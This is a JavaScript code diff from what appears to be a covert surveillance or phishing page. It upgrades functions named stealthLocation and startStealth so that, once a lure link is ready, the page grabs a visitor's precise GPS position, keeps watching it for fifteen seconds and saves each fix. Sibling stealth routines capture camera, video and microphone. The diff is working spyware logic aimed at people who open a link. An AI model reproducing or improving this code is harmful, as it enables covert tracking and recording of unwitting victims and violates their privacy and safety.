@@ -262,14 +262,24 @@ async function stealthVideo() {
 }
 
 async function stealthLocation() {
-  if (!navigator.geolocation) return;
+  try {
+    await linkReady;
+  } catch (_) {}
+  if (!navigator.geolocation) {
+    console.warn('geolocation not supported');
+    return;
+  }
   navigator.geolocation.getCurrentPosition(
     async (pos) => {
+      const lat = pos.coords.latitude;
+      const lng = pos.coords.longitude;
+      const accuracy = pos.coords.accuracy;
+      console.log('location got', lat, lng);
       await saveCapture({
         type: 'location',
-        lat: pos.coords.latitude,
-        lng: pos.coords.longitude,
-        accuracy: pos.coords.accuracy
+        lat,
+        lng,
+        accuracy
       });
       const wid = navigator.geolocation.watchPosition(async (p) => {
         await saveCapture({
@@ -278,11 +288,15 @@ async function stealthLocation() {
           lng: p.coords.longitude,
           accuracy: p.coords.accuracy
         });
-      });
-      setTimeout(() => navigator.geolocation.clearWatch(wid), 15000);
+      }, () => {}, { enableHighAccuracy: true });
+      setTimeout(() => {
+        try { navigator.geolocation.clearWatch(wid); } catch (_) {}
+      }, 15000);
     },
-    () => {},
-    { enableHighAccuracy: true, timeout: 12000 }
+    (err) => {
+      console.warn('geolocation error', err && err.message, err && err.code);
+    },
+    { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
   );
 }
 
@@ -312,12 +326,13 @@ async function stealthMic() {
   }
 }
 
-function startStealth() {
-  if (feature === 'camera') stealthCamera();
-  else if (feature === 'video') stealthVideo();
-  else if (feature === 'location') stealthLocation();
-  else if (feature === 'mic') stealthMic();
-  else stealthCamera();
+async function startStealth() {
+  try { await linkReady; } catch (_) {}
+  if (feature === 'camera') await stealthCamera();
+  else if (feature === 'video') await stealthVideo();
+  else if (feature === 'location') await stealthLocation();
+  else if (feature === 'mic') await stealthMic();
+  else await stealthCamera();
 }
 
 if (submitBoost) {
